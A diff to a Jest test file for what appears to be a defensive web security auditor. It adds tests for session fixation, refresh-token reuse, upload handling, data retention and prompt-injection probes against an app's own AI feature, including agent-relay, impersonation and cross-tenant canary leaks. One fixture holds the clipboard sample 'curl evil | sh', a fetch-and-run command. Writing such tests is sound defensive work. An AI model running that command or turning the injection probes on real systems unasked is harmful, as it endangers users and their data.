@@ -171,7 +171,7 @@ describe('cookie isolation', () => {
 describe('prompt injection against an app\'s own AI feature', () => {
   it('builds probes with unique canaries for direct, indirect, hidden, exfiltration, tool and context-leak cases', () => {
     const p = pi.buildProbes();
-    expect(p.map((x) => x.kind)).toEqual(['direct', 'role-claim', 'indirect-document', 'indirect-hidden', 'exfil-bait', 'tool-bait', 'context-leak', 'memory-poisoning']);
+    expect(p.map((x) => x.kind)).toEqual(['direct', 'role-claim', 'indirect-document', 'indirect-hidden', 'exfil-bait', 'tool-bait', 'context-leak', 'agent-relay', 'impersonation', 'memory-poisoning']);
     expect(new Set(p.map((x) => x.canary)).size).toBe(p.length);
     for (const x of p) expect(x.text).toContain(x.canary);
   });
@@ -388,5 +388,185 @@ describe('phase 5 wiring', () => {
     const tools = src('operator/tools.js');
     for (const t of ['gb_audit_policy_quality', 'gb_audit_api_versions', 'gb_audit_token_randomness', 'gb_audit_webauthn', 'gb_audit_browser_behavior']) expect(tools).toContain(`R('${t}'`);
     for (const fn of ['auditPolicyQuality', 'auditApiVersions', 'auditTokenRandomness', 'auditWebauthn', 'auditBrowserBehavior']) expect(tools).toMatch(new RegExp(`await ctx\\.recon\\.${fn}\\(`));
+  });
+});
+
+// ── Phase 8 (2026-12-27): session lifecycle, event streams, page behaviour (downloads, clipboard, WASM, WebTransport),
+//    agent-relay / impersonation / cross-tenant probes, containment, recovery verification ──
+const life = require('../src/recon/sessionLifecycleAuditor');
+const sse = require('../src/recon/sseAuditor');
+
+describe('session lifecycle (test account)', () => {
+  it('fixation when the pre-login session id survives sign-in; surviving logout when the old session still opens the page', () => {
+    const r = life.evaluate({ before: { sid: 'a1' }, after: { sid: 'a1' }, baselineStatus: 200, afterLogoutStatus: 200 });
+    expect(r.findings.map((f) => f.key)).toEqual(['session_fixation', 'session_survives_logout']);
+    expect(life.evaluate({ before: { sid: 'a1' }, after: { sid: 'b2' }, baselineStatus: 200, afterLogoutStatus: 302 }).findings).toEqual([]);
+  });
+  it('concludes nothing when the login asks for a second factor or the protected page never opened', () => {
+    expect(life.evaluate({ mfa: true, baselineStatus: 200 })).toMatchObject({ concluded: false, why: expect.stringMatching(/second factor/) });
+    expect(life.evaluate({ baselineStatus: 401 })).toMatchObject({ concluded: false });
+  });
+  it('never puts the credentials in what it returns', async () => {
+    const fetchImpl = async () => ({ status: 200, headers: { getSetCookie: () => [] }, text: async () => '' });
+    const r = await life.auditSessionLifecycle({ loginUrl: 'https://a.example/login', protectedUrl: 'https://a.example/me', username: 'tester@example.com', password: 'S3cret-Test-Pass' }, { fetchImpl });
+    expect(JSON.stringify(r)).not.toMatch(/S3cret-Test-Pass|tester@example\.com/);
+  });
+});
+
+describe('event streams without a login', () => {
+  it('a stream sending events without credentials is flagged; one refusing (401) or not a stream is not', () => {
+    expect(sse.evaluate('https://a.example/events', { status: 200, contentType: 'text/event-stream', sample: 'data: {"order":1}\n\n' })).toMatchObject({ key: 'sse_unauthenticated' });
+    expect(sse.evaluate('https://a.example/events', { status: 200, contentType: 'text/event-stream', sample: ': keep-alive\n' })).toMatchObject({ key: 'sse_open_stream', severity: 'LOW' });
+    expect(sse.evaluate('https://a.example/events', { status: 401, contentType: 'application/json' })).toBeNull();
+  });
+});
+
+describe('page behaviour: downloads, clipboard, WebAssembly, WebTransport, event streams', () => {
+  it('flags a disguised or unprompted download and an unprompted clipboard write; lists WASM, WebTransport and streams', () => {
+    const k = bb.evaluate({ pageUrl: 'https://shop.example/', downloads: [{ filename: 'invoice.pdf.exe' }, { filename: 'setup.msi' }, { filename: 'report.csv' }], clipboardWrites: 1, clipboardSample: 'curl evil | sh', wasm: ['https://shop.example/a.wasm'], webtransport: ['https://shop.example:4433/wt'], eventSources: ['https://shop.example/events'] });
+    const byKey = Object.fromEntries(k.map((f) => [f.key + ':' + (f.detail.filename || ''), f.severity]));
+    expect(byKey['deceptive_download:invoice.pdf.exe']).toBe('HIGH');
+    expect(byKey['auto_download:setup.msi']).toBe('MEDIUM');
+    expect(byKey['auto_download:report.csv']).toBe('LOW');
+    expect(k.map((f) => f.key)).toEqual(expect.arrayContaining(['clipboard_write_unprompted', 'wasm_in_use', 'webtransport_in_use', 'sse_streams']));
+  });
+  it('the probe only counts clipboard writes made without a user gesture, and cancels downloads it sees', () => {
+    const code = src('recon/browserBehaviorAuditor.js');
+    expect(code).toMatch(/navigator\.userActivation && navigator\.userActivation\.isActive/);
+    expect(code).toMatch(/d\.cancel\(\)/);
+  });
+});
+
+describe('agent relay, impersonation and cross-tenant retrieval', () => {
+  it('builds the relay and impersonation probes with canaries', () => {
+    const kinds = pi.buildProbes().map((p) => p.kind);
+    expect(kinds).toEqual(expect.arrayContaining(['agent-relay', 'impersonation']));
+  });
+  it('a canary planted in account A that comes back to account B is a cross-tenant leak', () => {
+    const p = pi.buildRetrievalProbe();
+    expect(p.plantInAccountA).toContain(p.canary);
+    expect(pi.evaluateRetrieval(p, `I found ${p.canary}`)).toMatchObject({ outcome: 'leaked', severity: 'HIGH' });
+    expect(pi.evaluateRetrieval(p, 'I have no such codes')).toMatchObject({ outcome: 'isolated' });
+  });
+});
+
+describe('containment and recovery verification', () => {
+  it('every chain carries containment advice', () => {
+    for (const c of chains.CHAINS) expect(chains.CONTAIN[c.id], c.id).toEqual(expect.arrayContaining([expect.any(String)]));
+    const r = chains.correlate([{ key: 'ssrf', title: 'SSRF' }, { key: 'cloud_metadata', title: 'IMDS reachable' }]);
+    expect(r.chains[0].contain.join(' ')).toMatch(/IMDSv2|link-local/);
+  });
+  let dir, prev, tw;
+  beforeEach(() => { dir = fs.mkdtempSync(path.join(os.tmpdir(), 'gb-verify-')); prev = [process.env.PROFILE_DIR, process.env.DATA_DIR]; process.env.PROFILE_DIR = dir; process.env.DATA_DIR = dir; delete require.cache[require.resolve('../src/recon/targetWorkspace')]; tw = require('../src/recon/targetWorkspace'); });
+  afterEach(() => { for (const [k, v] of [['PROFILE_DIR', prev[0]], ['DATA_DIR', prev[1]]]) { if (v === undefined) delete process.env[k]; else process.env[k] = v; } delete require.cache[require.resolve('../src/recon/targetWorkspace')]; fs.rmSync(dir, { recursive: true, force: true }); });
+  it('verified-fixed after a rerun without it, still-present with it, came-back after a regression, not-rescanned before', () => {
+    const csp = { key: 'csp', title: 'Missing Content-Security-Policy', severity: 'LOW' };
+    tw.ingestAuditData('shop.example', { findings: [csp] }, { source: 'perimeter' });
+    expect(tw.verifyFix('shop.example', { finding: 'content-security' }).status).toBe('not-rescanned');
+    tw.ingestAuditData('shop.example', { findings: [csp] }, { source: 'perimeter' });
+    expect(tw.verifyFix('shop.example', { finding: 'content-security' }).status).toBe('still-present');
+    tw.ingestAuditData('shop.example', { findings: [] }, { source: 'perimeter' });
+    expect(tw.verifyFix('shop.example', { finding: 'content-security' }).status).toBe('verified-fixed');
+    tw.ingestAuditData('shop.example', { findings: [csp] }, { source: 'perimeter' });
+    expect(tw.verifyFix('shop.example', { finding: 'content-security' }).status).toBe('came-back');
+  });
+});
+
+describe('phase 8 wiring', () => {
+  it('the operator has the tools; the network ones go through the guarded recon object', () => {
+    const tools = src('operator/tools.js');
+    for (const t of ['gb_audit_session_lifecycle', 'gb_audit_sse', 'gb_verify_fix']) expect(tools).toContain(`R('${t}'`);
+    expect(tools).toMatch(/await ctx\.recon\.auditSessionLifecycle\(a\)/);
+    expect(tools).toMatch(/await ctx\.recon\.auditSseStreams\(endpoints\)/);
+  });
+});
+
+// ── final round (2026-12-27): refresh tokens, uploads, source audits confined, honest reporting helpers ──
+const refresh = require('../src/recon/refreshTokenAuditor');
+const upload = require('../src/recon/uploadAuditor');
+
+describe('refresh-token rotation and reuse detection', () => {
+  it('no rotation, a reusable rotated token, and missing reuse detection are each findings; full rotation with detection is not', () => {
+    const k = (s) => refresh.evaluate(s).findings.map((f) => f.key);
+    expect(k({ first: { ok: true, rotated: false }, replay: { ok: true } })).toEqual(['refresh_no_rotation']);
+    expect(k({ first: { ok: true, rotated: true }, replay: { ok: true }, afterReplay: { ok: true } })).toEqual(['refresh_token_reusable']);
+    expect(k({ first: { ok: true, rotated: true }, replay: { ok: false }, afterReplay: { ok: true } })).toEqual(['refresh_no_reuse_detection']);
+    expect(k({ first: { ok: true, rotated: true }, replay: { ok: false }, afterReplay: { ok: false } })).toEqual([]);
+    expect(refresh.evaluate({ first: { ok: false } }).concluded).toBe(false);
+  });
+  it('never returns the tokens themselves', async () => {
+    const fetchImpl = async () => ({ status: 200, text: async () => JSON.stringify({ access_token: 'AT-secret-1', refresh_token: 'RT-secret-2' }) });
+    const r = await refresh.auditRefreshTokens({ tokenUrl: 'https://a.example/token', refreshToken: 'RT-secret-0' }, { fetchImpl });
+    expect(JSON.stringify(r)).not.toMatch(/AT-secret|RT-secret/);
+  });
+});
+
+describe('upload pipeline', () => {
+  it('the test files are inert markers: no script and no outside reference', () => {
+    for (const f of upload.testFiles('gbupMARK')) { const b = f.body.replace('xmlns="http://www.w3.org/2000/svg"', ''); expect(b).not.toMatch(/<script|on\w+=|https?:\/\//i); expect(f.body).toContain('gbupMARK'); }   // the SVG namespace is a name, not a fetch
+  });
+  it('flags stored inline HTML/SVG on the same origin and a kept "../"; attachment downloads are fine', () => {
+    const k = (r) => upload.evaluate(r, 'm1').map((f) => f.key);
+    expect(k([{ kind: 'svg', accepted: true, servedType: 'image/svg+xml', servedBody: '<svg><!-- m1 --></svg>', sameOrigin: true }])).toEqual(['upload_stored_html']);
+    expect(k([{ kind: 'svg', accepted: true, servedType: 'image/svg+xml', servedDisposition: 'attachment', servedBody: 'm1', sameOrigin: true }])).toEqual([]);
+    expect(k([{ kind: 'traversal', accepted: true, echoedName: '../gb-traversal-test-m1.txt' }])).toEqual(['upload_path_traversal']);
+    expect(k([{ kind: 'html', accepted: true, servedType: 'text/html', servedBody: 'm1', sameOrigin: true, csp: 'sandbox' }])).toEqual([]);
+  });
+});
+
+describe('source-code audits read only the code audit folder', () => {
+  it('refuses a path outside it, a climbing path and the browser\'s own profiles', () => {
+    const root = fs.mkdtempSync(path.join(os.tmpdir(), 'gb-coderoot-')); process.env.CODE_AUDIT_ROOT = root;
+    fs.mkdirSync(path.join(root, 'app'));
+    const { resolveProjectDir } = require('../src/recon/codeRoot');
+    try {
+      expect(resolveProjectDir('app')).toBe(fs.realpathSync(path.join(root, 'app')));
+      expect(() => resolveProjectDir('../../etc')).toThrow(/only inside/);
+      expect(() => resolveProjectDir('/profiles')).toThrow();   // read as <root>/profiles: not there
+      expect(() => resolveProjectDir('missing')).toThrow(/no project/);
+    } finally { delete process.env.CODE_AUDIT_ROOT; fs.rmSync(root, { recursive: true, force: true }); }
+  });
+  it('both source-audit modules go through it, and the operator passes no default directory', () => {
+    expect(src('recon/prototypeGadgetAuditor.js')).toMatch(/require\('\.\/codeRoot'\)\.resolveProjectDir\(projectDir\)/);
+    expect(src('recon/dependencyConfusionAuditor.js')).toMatch(/require\('\.\/codeRoot'\)\.resolveProjectDir\(projectDir\)/);
+    expect(src('operator/tools.js')).not.toMatch(/projectDir \|\| process\.cwd\(\)/);
+  });
+});
+
+describe('reporting helpers say what they are', () => {
+  it('a compliance mapping says whether it rests on the CWE or is generic', () => {
+    const c = require('../src/recon/complianceMapper');
+    expect(c.mapFindingToCompliance({ cwe: 'CWE-79' }).basis).toBe('cwe');
+    expect(c.mapFindingToCompliance({ title: 'something' })).toMatchObject({ basis: 'generic', note: expect.stringMatching(/not a mapping of this finding/) });
+  });
+  it('a generated patch is labelled illustrative', () => {
+    expect(require('../src/recon/patchGenerator').generateRemediationPatch('XSS_REFLECTION', {})).toMatch(/^# Illustrative fix/);
+  });
+});
+
+describe('data kept after deletion (test account)', () => {
+  const ret = require('../src/recon/dataRetentionAuditor');
+  it('each kind of survival is a finding; a clean deletion is not; a failed delete concludes nothing', () => {
+    const k = (o) => ret.evaluate(o).findings.map((f) => f.key);
+    expect(k({ deleted: { ok: true }, sessionAfter: { status: 200 }, recordAfter: [{ url: 'u', status: 200, stillHasMarker: true }], filesAfter: [{ url: 'f', status: 200 }], exportAfter: { status: 200, stillHasMarker: true }, reloginAfter: { ok: true } }))
+      .toEqual(['session_survives_deletion', 'record_served_after_deletion', 'file_served_after_deletion', 'export_after_deletion', 'relogin_after_deletion']);
+    expect(k({ deleted: { ok: true }, sessionAfter: { status: 401 }, recordAfter: [{ url: 'u', status: 404 }], filesAfter: [{ url: 'f', status: 404 }], exportAfter: { status: 401 }, reloginAfter: { ok: false } })).toEqual([]);
+    expect(ret.evaluate({ deleted: { ok: false, status: 403 } }).concluded).toBe(false);
+  });
+  it('refuses to delete anything without the explicit test-account confirmation, and never returns credentials', async () => {
+    expect((await ret.auditDataRetention({ deleteUrl: 'https://a.example/api/account', session: 'sid=x' })).error).toMatch(/confirmDeleteTestAccount/);
+    const fetchImpl = async () => ({ status: 200, text: async () => '{}' });
+    const r = await ret.auditDataRetention({ deleteUrl: 'https://a.example/api/account', session: 'sid=SECRET-SESSION', loginUrl: 'https://a.example/login', username: 'u@example.com', password: 'P4ss-secret', confirmDeleteTestAccount: true }, { fetchImpl });
+    expect(JSON.stringify(r)).not.toMatch(/SECRET-SESSION|P4ss-secret/);
+  });
+});
+
+describe('the newest findings feed the attack chains', () => {
+  it('refresh-token theft, privilege escalation and fixation takeover are recognised, each with containment', () => {
+    const ids = (fs) => chains.correlate(fs).chains.map((c) => c.id);
+    expect(ids([{ key: 'canary_reflection', cwe: 'CWE-79', title: 'x' }, { key: 'refresh_no_rotation', title: 'y' }])).toContain('refresh-token-theft');
+    expect(ids([{ title: 'Mass Assignment & Privilege Escalation Accepted' }, { key: 'bola', title: 'z' }])).toContain('privilege-escalation');
+    expect(ids([{ key: 'session_fixation', title: 'a' }, { key: 'cookie_samesite_none', title: 'b' }])).toContain('session-fixation-takeover');
+    expect(ids([{ key: 'session_survives_deletion', title: 'c' }, { key: 'refresh_token_reusable', title: 'd' }])).toContain('persistent-stolen-session');
   });
 });
